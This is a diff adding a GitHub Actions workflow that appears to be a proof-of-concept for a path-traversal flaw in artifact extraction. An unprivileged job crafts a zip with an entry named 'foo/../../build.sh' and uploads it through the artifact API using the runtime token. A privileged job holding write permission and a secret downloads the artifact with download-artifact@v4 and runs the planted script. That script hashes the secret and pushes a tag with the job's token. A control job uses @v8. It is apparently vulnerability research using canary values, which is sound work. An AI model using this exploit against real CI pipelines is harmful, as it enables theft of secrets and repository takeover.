@@ -1,0 +1,57 @@
+name: art024
+on: workflow_dispatch
+jobs:
+  untrusted:                        # read-only token, no secrets: builds a crafted artifact
+    runs-on: ubuntu-latest
+    permissions: {contents: read}
+    steps:
+      - name: build crafted.zip (entry foo/../../build.sh has no leading ../)
+        run: |
+          python3 - <<'PY'
+          import zipfile
+          payload = r'''echo "PWNED: artifact-supplied build.sh is running in job $GITHUB_JOB"
+          echo "PWNED: secrets.CANARY_024 sha256=$(printf %s "$CANARY" | sha256sum | cut -d' ' -f1)"
+          git push -q origin "$GITHUB_SHA:refs/tags/pwned-by-artifact" && echo "PWNED: pushed refs/tags/pwned-by-artifact with this job's GITHUB_TOKEN"
+          '''
+          z = zipfile.ZipFile('crafted.zip', 'w')
+          z.writestr('benign.txt', 'hello\n')
+          z.writestr('foo/../../build.sh', payload)
+          z.close()
+          PY
+      - name: upload crafted.zip verbatim through the artifact v4 API
+        uses: actions/github-script@v7
+        with:
+          script: |
+            const fs = require('fs');
+            const token = process.env.ACTIONS_RUNTIME_TOKEN, base = process.env.ACTIONS_RESULTS_URL;
+            const claims = JSON.parse(Buffer.from(token.split('.')[1], 'base64').toString());
+            const m = claims.scp.match(/Actions\.Results:([^:\s]+):([^:\s]+)/);
+            const ids = { workflow_run_backend_id: m[1], workflow_job_run_backend_id: m[2] };
+            const h = { 'Authorization': `Bearer ${token}`, 'Content-Type': 'application/json', 'Accept': 'application/json' };
+            const zip = fs.readFileSync('crafted.zip');
+            const c = await (await fetch(base + 'twirp/github.actions.results.api.v1.ArtifactService/CreateArtifact', { method: 'POST', headers: h, body: JSON.stringify({ ...ids, name: 'crafted', version: 4 }) })).json();
+            const put = await fetch(c.signed_upload_url, { method: 'PUT', headers: { 'x-ms-blob-type': 'BlockBlob', 'Content-Type': 'zip' }, body: zip });
+            const f = await (await fetch(base + 'twirp/github.actions.results.api.v1.ArtifactService/FinalizeArtifact', { method: 'POST', headers: h, body: JSON.stringify({ ...ids, name: 'crafted', size: String(zip.length) }) })).json();
+            core.info(`crafted: create ok=${c.ok} put=${put.status} finalize=${JSON.stringify(f)}`);
+  privileged-v4:                    # write token + secret; downloads the artifact with @v4
+    needs: untrusted
+    runs-on: ubuntu-latest
+    permissions: {contents: write}
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/download-artifact@v4
+        with: {name: crafted, path: dl}
+      - name: build
+        env: {CANARY: "${{ secrets.CANARY_024 }}"}
+        run: bash build.sh
+  control-v8:                       # identical, fixed major
+    needs: untrusted
+    runs-on: ubuntu-latest
+    permissions: {contents: write}
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/download-artifact@v8
+        with: {name: crafted, path: dl}
+      - name: build
+        env: {CANARY: "${{ secrets.CANARY_024 }}"}
+        run: bash build.sh
